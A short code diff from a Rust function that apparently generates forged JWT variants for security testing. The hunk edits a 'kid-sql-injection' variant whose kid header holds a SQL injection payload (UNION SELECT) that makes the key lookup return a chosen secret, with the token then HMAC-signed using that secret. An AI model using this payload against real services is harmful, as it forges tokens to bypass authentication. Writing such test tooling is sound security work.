@@ -328,12 +328,12 @@ pub fn forge_jwt_variants(token: &str, opts: &JwtForgeOptions) -> Result<JwtForg
     );
     push(
         "kid-sql-injection",
-        "kid makes a key lookup query return 'pnt'; the token is HS256-signed with 'pnt'.".into(),
+        "kid makes a key lookup query return 'x'; the token is HS256-signed with 'x'.".into(),
         &with(&[
             ("alg", json!("HS256")),
-            ("kid", json!("x' UNION SELECT 'pnt'-- -")),
+            ("kid", json!("x' UNION SELECT 'x'-- -")),
         ]),
-        &|input| hmac::<Sha256>(64, b"pnt", input),
+        &|input| hmac::<Sha256>(64, b"x", input),
     );
     let mut jwks_json = String::new();
     if let Some((key, rng)) = FORGE_KEY.as_ref() {
